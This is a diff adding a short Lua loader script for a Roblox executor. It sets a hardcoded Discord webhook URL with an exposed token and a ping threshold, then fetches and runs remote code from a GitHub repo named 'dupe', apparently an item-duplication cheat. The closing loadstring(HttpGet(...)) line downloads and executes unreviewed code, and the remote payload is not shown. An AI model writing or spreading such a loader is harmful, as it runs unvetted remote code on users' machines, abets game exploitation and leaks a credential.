@@ -1,0 +1,20 @@
+local Webhook = "https://discord.com/api/webhooks/1326670772852494466/LRIAsp4AIzGStUCzoYwvfEGTMI-UvEJSK-8I8DtfHhmlNIh40iZZ8G6xS2PXO_c0VrHg"
+
+local CustomPingValue = "20m" -- Default: "20m". Change this to your preference.
+
+
+-- =================================================================================
+--      SCRIPT LOADER - DO NOT EDIT BELOW THIS LINE
+-- =================================================================================
+
+if Webhook and Webhook:match("discord.com/api/webhooks") then
+    getgenv().UserWebhookURL = Webhook
+else
+    return -- Silently stop if webhook is invalid
+end
+
+local multipliers = {k = 1e3, m = 1e6, b = 1e9}
+local num, suffix = type(CustomPingValue) == "string" and CustomPingValue:lower():match("([%d.]+)([kmb])$") or nil
+getgenv().UserPingThreshold = (num and tonumber(num) * multipliers[suffix]) or tonumber(CustomPingValue) or 50e6
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/LXZRz/dupe/main/dupe.lua', true))()
